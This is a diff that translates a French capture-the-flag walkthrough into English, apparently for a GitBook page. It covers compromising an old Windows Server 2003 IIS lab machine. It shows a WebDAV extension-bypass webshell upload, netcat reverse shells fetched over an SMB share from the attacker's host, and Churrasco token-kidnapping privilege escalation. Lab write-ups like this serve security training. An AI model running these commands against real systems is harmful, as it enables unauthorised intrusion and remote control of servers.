@@ -32,21 +32,21 @@ layout:
 * Token Kidnapping - Churrasco \[Privilege Escalation]
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (872).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (873).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.15 -oG allPorts
@@ -54,9 +54,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.15 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (874).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**
+**Port Version Scan with Nmap :**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80 10.10.10.15 -oN targeted
@@ -70,33 +70,33 @@ nmap -sCV -p80 10.10.10.15 -oN targeted
 
 ## Vulnerability webDAV
 
-Le port 80 est ouvert, et le serveur supporte WebDAV. Cela nous permet potentiellement de téléverser des fichiers via la méthode PUT et de les renommer avec MOVE.
+Port 80 is open, and the server supports WebDAV. This potentially allows us to upload files via the PUT method and rename them with MOVE.
 
 <figure><img src="../../../.gitbook/assets/image (877).png" alt=""><figcaption></figcaption></figure>
 
-Créez un fichier de test :
+Create a test file:
 
 ```bash
 echo "this is a test" > test.txt
 ```
 
-Connectez-vous au serveur avec l’outil **cadaver** :
+Connect to the server with the **cadaver** tool:
 
 ```bash
 cadaver 10.10.10.15
 ```
 
-Essayez d’uploader le fichier avec la commande PUT :
+Try to upload the file with the PUT command:
 
 <figure><img src="../../../.gitbook/assets/image (879).png" alt=""><figcaption></figcaption></figure>
 
-* Résultat : Succès.
+* Result: Success.
 
 <figure><img src="../../../.gitbook/assets/image (878).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### **Upload d’une WebShell**
 
-Copiez une WebShell ASPX préexistante :
+Copy a pre-existing WebShell ASPX:
 
 ```bash
 cp /usr/share/davtest/backdoors/aspx_cmd.aspx .
@@ -108,7 +108,7 @@ Essayez de l’uploader directement :
 put aspx_cmd.aspx
 ```
 
-Résultat : Échec (le serveur bloque les fichiers avec l’extension .aspx).
+Result: Failed (server blocks files with.aspx extension).
 
 <figure><img src="../../../.gitbook/assets/image (880).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -118,17 +118,17 @@ Changez l’extension en **.txt** :
 mv aspx_cmd.aspx cmd.txt
 ```
 
-Réessayez l’upload:
+Try the upload again:
 
 ```powershell
 PUT cmd.txt
 ```
 
-* Résultat : Succès.
+* Result: Success.
 
 <figure><img src="../../../.gitbook/assets/image (882).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### Renommez le fichier avec MOVE pour rétablir l’extension :
+#### Rename the file with MOVE to restore the extension:
 
 ```powershell
 move cmd.txt cmd.aspx
@@ -136,31 +136,31 @@ move cmd.txt cmd.aspx
 
 <figure><img src="../../../.gitbook/assets/image (883).png" alt=""><figcaption></figcaption></figure>
 
-Accédez à la WebShell via le navigateur :
+Access WebShell via the browser:
 
 <figure><img src="../../../.gitbook/assets/image (884).png" alt=""><figcaption></figcaption></figure>
 
 ### **Reverse Shell via la WebShell :**
 
-Placez un exécutable Netcat dans le répertoire courant :
+Place a Netcat executable in the current directory:
 
 ```bash
 cp /usr/share/SecLists/Web-Shells/FuzzDB/nc.exe .
 ```
 
-Lancez un serveur SMB pour partager le fichier :
+Run an SMB server to share the file:
 
 ```bash
 smbserver.py smbFolder $(pwd) -smb2support
 ```
 
-Mettez votre machine en écoute sur le port 443 :
+Listen to your machine on port 443:
 
 ```bash
 sudo rlwrap nc -nvlp 443
 ```
 
-Exécutez la commande de reverse shell depuis la WebShell :
+Run reverse shell command from WebShell:
 
 ```bash
 \\10.10.14.30\smbFolder\nc.exe -e cmd 10.10.14.30 443
@@ -172,7 +172,7 @@ Exécutez la commande de reverse shell depuis la WebShell :
 
 ### Explotation du Kernel - Windows Server 2003
 
-À l'aide de la commande `systeminfo`, nous constatons que l'équipement est très ancien (Windows Server 2003) :
+Using the `systeminfo` command, we find that the equipment is very old (Windows Server 2003):
 
 ```bash
 systeminfo
@@ -180,29 +180,29 @@ systeminfo
 
 <figure><img src="../../../.gitbook/assets/image (2658).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons également le privilège `SeImpersonatePrivilege`, ce qui nous permet de tenter une élévation de privilèges.
+We also have the `SeImpersonatePrivilege` privilege, which allows us to try to raise privileges.
 
 <figure><img src="../../../.gitbook/assets/image (2662).png" alt=""><figcaption></figcaption></figure>
 
-Pour contourner cette limitation, nous allons utiliser l'outil **churrasco.exe**.
+To circumvent this limitation, we will use the **churrasco.exe** tool.
 
 {% embed url="https://github.com/Re4son/Churrasco/raw/master/churrasco.exe" %}
 
-**Transfert de fichier Windows (SMB)**
+** Windows File Transfer (SMB)**
 
-> Nous utilisons **smbserver.py** pour partager un répertoire contenant le fichier exploit 40627.exe Ce fichier est ensuite copié sur la machine cible.
+> We use **smbserver.py** to share a directory containing the exploit file 40627.exe This file is then copied to the target machine.
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-Depuis la machine cible, nous copions le fichier malveillant à l'aide de la commande SMB :
+From the target machine, we copied the malicious file using the SMB command:
 
 ```bash
 copy \\10.10.14.30\share\churrasco.exe churrasco.exe
 ```
 
-Nous pouvons alors exécuter n'importe quelle commande avec ce binaire, par exemple :
+We can then execute any command with this binary, for example:
 
 ```powershell
 .\churrasco.exe "whoami"
@@ -210,21 +210,21 @@ Nous pouvons alors exécuter n'importe quelle commande avec ce binaire, par exem
 
 <figure><img src="../../../.gitbook/assets/image (2663).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Établir une reverse shell**
+**Establish shell reverse**
 
-Pour établir une reverse shell, nous écoutons sur le port 443 :
+To establish a shell reverse, we listen to port 443:
 
 ```bash
 sudo rlwrap nc -nvlp 443
 ```
 
-Nous créons à nouveau un serveur SMB avec **nc.exe** :
+We re-create an SMB server with **nc.exe**:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-Enfin, nous exécutons la reverse shell avec la commande suivante :
+Finally, we execute the reverse shell with the following command:
 
 ```bash
 .\churrasco.exe "\\10.10.14.30\share\nc.exe -e cmd 10.10.14.30 443"
